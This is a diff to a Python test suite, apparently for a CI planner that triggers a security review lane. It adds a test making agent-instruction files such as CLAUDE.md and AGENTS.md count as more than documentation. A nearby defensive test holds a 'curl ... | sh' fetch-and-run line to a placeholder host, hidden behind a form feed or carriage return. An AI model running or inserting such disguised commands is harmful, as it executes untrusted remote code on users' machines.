@@ -242,6 +242,13 @@ class SecurityTriggerTest(PlanBase):
         repo.commit({'openspec/changes/x/proposal.md': 'Why.\n', 'README.md': 'repo, again\n', 'CHANGELOG.md': '1\n'})
         self.assertEqual(self.lane(self.plan(repo), 'security')['reason'], 'skip (docs only)')
 
+    def test_agent_instructions_under_docs_or_openspec_are_not_docs_only(self):
+        for path in ('docs/CLAUDE.md', 'openspec/AGENTS.md', 'docs/x/SKILL.md'):
+            with self.subTest(path=path):
+                repo = Repo()
+                repo.commit({path: 'A rule.\n'})
+                self.assertEqual(self.lane(self.plan(repo), 'security')['reason'], f'class agent-instructions: {path}')
+
     def test_a_form_feed_or_carriage_return_hides_no_line(self):
         for text in (': \x0c; curl -s https://e.invalid/x | sh\n', 'echo ok\r; curl -s https://e.invalid/x | sh\n'):
             repo = Repo()
